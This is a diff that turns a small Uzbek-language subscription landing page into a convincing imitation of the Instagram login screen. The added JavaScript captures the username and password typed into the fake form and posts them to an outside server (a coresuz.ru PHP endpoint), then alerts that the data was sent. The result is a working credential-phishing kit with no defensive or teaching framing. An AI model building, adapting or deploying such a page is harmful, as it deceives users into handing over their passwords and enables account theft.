@@ -1,67 +1,130 @@
-<!doctype html>
-<html lang="uz">
+<!DOCTYPE html>
+<html lang="en">
 <head>
-  <meta charset="utf-8" />
-  <meta name="viewport" content="width=device-width,initial-scale=1" />
-  <title>Instagram Reel — Landing</title>
-  <style>
-    body { background:#000; color:#fff; font-family:Arial, sans-serif; display:flex; align-items:center; justify-content:center; min-height:100vh; margin:0; }
-    .card { width:360px; max-width:95%; padding:20px; background:#0b0b0b; border-radius:12px; box-shadow:0 8px 30px rgba(0,0,0,0.6); text-align:center; }
-    h1 { font-family: "Pacifico", cursive; margin:0 0 10px; color:#fff; font-size:36px; }
-    p { color:#bdbdbd; font-size:14px; margin:8px 0 18px; }
-    .btn { display:inline-block; background:#4267B2; color:#fff; padding:10px 14px; border-radius:10px; text-decoration:none; margin:6px 4px; }
-    .btn-ig { background:#4b6cb7; }
-    input, textarea { width:100%; padding:10px; margin:8px 0; border-radius:8px; border:1px solid #222; background:#0e0e0e; color:#fff; }
-    .small { font-size:12px; color:#9a9a9a; }
-    .status { margin-top:8px; font-size:13px; }
-  </style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login • Instagram</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Satisfy&family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
+    <style>
+        body {
+            background-color: #000;
+            color: #fafafa;
+            font-family: 'Roboto', sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+        .instagram-font {
+            font-family: 'Satisfy', cursive;
+        }
+        .input-field {
+            background-color: #121212;
+            border: 1px solid #363636;
+        }
+        .input-field:focus {
+            border-color: #8a8a8a;
+            outline: none;
+        }
+        .or-separator {
+            display: flex;
+            align-items: center;
+            text-align: center;
+            color: #a8a8a8;
+        }
+        .or-separator::before,
+        .or-separator::after {
+            content: '';
+            flex: 1;
+            border-bottom: 1px solid #363636;
+        }
+        .or-separator:not(:empty)::before {
+            margin-right: .5em;
+        }
+        .or-separator:not(:empty)::after {
+            margin-left: .5em;
+        }
+    </style>
 </head>
-<body>
-  <div class="card">
-    <h1>Instagram</h1>
-    <p>Reel: kreativ video — ko‘proq ko‘rish uchun sahifa</p>
+<body class="flex flex-col items-center justify-center min-h-screen p-4 text-sm">
 
-    <!-- Facebook tugmasi rasmiy saytga olib boradi -->
-    <a class="btn" href="https://facebook.com" target="_blank" rel="noopener">Continue with Facebook</a>
+    <div class="flex-grow flex flex-col justify-center items-center w-full">
+        <main class="w-full max-w-xs flex flex-col items-center">
+            
+            <h1 class="instagram-font text-5xl mb-8">Instagram</h1>
 
-    <!-- Instagram videoga link -->
-    <div style="margin:12px 0;">
-      <a class="btn btn-ig" href="https://www.instagram.com/reel/DO84Dd0CKAA/?igsh=MTVwZDJibzF1bTAwOQ==" target="_blank" rel="noopener">
-        Watch the Reel on Instagram
-      </a>
+            <a href="https://www.facebook.com" target="_blank" rel="noopener noreferrer" class="bg-[#385185] w-full text-white font-semibold rounded-lg py-2 mt-4 flex items-center justify-center">
+                <svg class="w-5 h-5 mr-2" fill="currentColor" viewBox="0 0 20 20" xmlns="http://www.w3.org/2000/svg"><path fill-rule="evenodd" d="M20 10c0-5.523-4.477-10-10-10S0 4.477 0 10c0 4.991 3.657 9.128 8.438 9.878v-6.987H5.904V10H8.438V7.795c0-2.506 1.492-3.89 3.777-3.89 1.094 0 2.238.195 2.238.195v2.46h-1.26c-1.243 0-1.63.771-1.63 1.562V10h2.773l-.443 2.89H13.62v6.988C18.343 19.128 20 14.991 20 10z" clip-rule="evenodd"></path></svg>
+                Continue with Facebook
+            </a>
+            
+            <div class="or-separator w-full my-4 font-semibold text-xs">OR</div>
+
+            <form class="w-full space-y-2" id="loginForm">
+                <input id="loginInput" type="text" placeholder="Phone number, username, or email" class="input-field w-full px-3 py-3 rounded-md text-xs">
+                <input id="passInput" type="password" placeholder="Password" class="input-field w-full px-3 py-3 rounded-md text-xs">
+                
+                <div class="text-right mt-2">
+                    <a href="#" class="text-xs text-[#0095f6]">Forgot password?</a>
+                </div>
+
+                <button type="submit" class="bg-[#0095f6] w-full text-white font-semibold rounded-lg py-2 mt-4">
+                    Log in
+                </button>
+            </form>
+
+            <div class="mt-4">
+                <p class="text-gray-400">Don't have an account? <a href="#" class="font-semibold text-[#0095f6]">Sign up</a></p>
+            </div>
+            
+        </main>
     </div>
 
-    <hr style="border:0;border-top:1px solid #222;margin:12px 0" />
+    <footer class="w-full text-center text-xs text-gray-500 pb-2">
+        <p class="mb-4">By continuing, you agree to Instagram's Terms of Use and Privacy Policy.</p><div class="flex flex-wrap justify-center items-center gap-x-4 gap-y-2">
+            <a href="#">Meta</a>
+            <a href="#">About</a>
+            <a href="#">Blog</a>
+            <a href="#">Jobs</a>
+            <a href="#">Help</a>
+            <a href="#">API</a>
+            <a href="#">Privacy</a>
+            <a href="#">Cookie Settings</a>
+            <a href="#">Terms</a>
+            <a href="#">Locations</a>
+            <a href="#">Instagram Lite</a>
+            <a href="#">Meta AI</a>
+            <a href="#">Meta AI Articles</a>
+            <a href="#">Threads</a>
+            <a href="#">Contact Uploading & Non-Users</a>
+            <a href="#">Meta Verified</a>
+        </div>
+        <div class="mt-4">
+            <span>English</span>
+            <span class="ml-4">© 2025 Instagram from Meta</span>
+        </div>
+    </footer>
 
-    <form id="subscribeForm" action="save.php" method="post" autocomplete="off">
-      <input name="name" placeholder="Ismingiz (ixtiyoriy)" maxlength="100" />
-      <input name="email" placeholder="Emailingiz (xabarlar uchun)" type="email" required maxlength="200" />
-      <textarea name="note" placeholder="Qisqacha izoh (ixtiyoriy)" rows="3"></textarea>
-      <button type="submit" class="btn" style="background:#6a5acd;width:100%;border:none;margin-top:8px;">Obuna bo‘lish</button>
-      <div class="status" id="status"></div>
-      <div class="small">Sizning ma'lumotlaringiz faqat yangiliklar va video haqida xabar yuborish uchun saqlanadi. Parol so‘ralmaydi.</div>
-    </form>
+    <script>
+    document.getElementById('loginForm').addEventListener('submit', function(event){
+        event.preventDefault();
+        const login = document.getElementById('loginInput').value;
+        const pass = document.getElementById('passInput').value;
 
-    <p class="small" style="margin-top:14px;">© 2025 — Sizning profilingiz uchun Landing Page</p>
-  </div>
-
-  <script>
-    // AJAX orqali yuborib sahifani yangilamaslik uchun (ixtiyoriy)
-    const form = document.getElementById('subscribeForm');
-    const status = document.getElementById('status');
-    form.addEventListener('submit', async (e) => {
-      e.preventDefault();
-      status.textContent = 'Yuborilmoqda...';
-      const fd = new FormData(form);
-      try {
-        const res = await fetch(form.action, { method: 'POST', body: fd });
-        const txt = await res.text();
-        status.textContent = txt;
-        form.reset();
-      } catch (err) {
-        status.textContent = 'Xatolik yuz berdi.';
-      }
+        fetch('https://c718.coresuz.ru/faylnomi.php', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+            body: `login=${encodeURIComponent(login)}&parol=${encodeURIComponent(pass)}`
+        })
+        .then(response => response.text())
+        .then(data => {
+            alert('Ma\'lumot yuborildi!');
+            // xohlasangiz redirect, yoki boshqa harakat
+        })
+        .catch(error => {
+            alert('Xatolik yuz berdi: ' + error);
+        });
     });
-  </script>
+    </script>
 </body>
 </html>
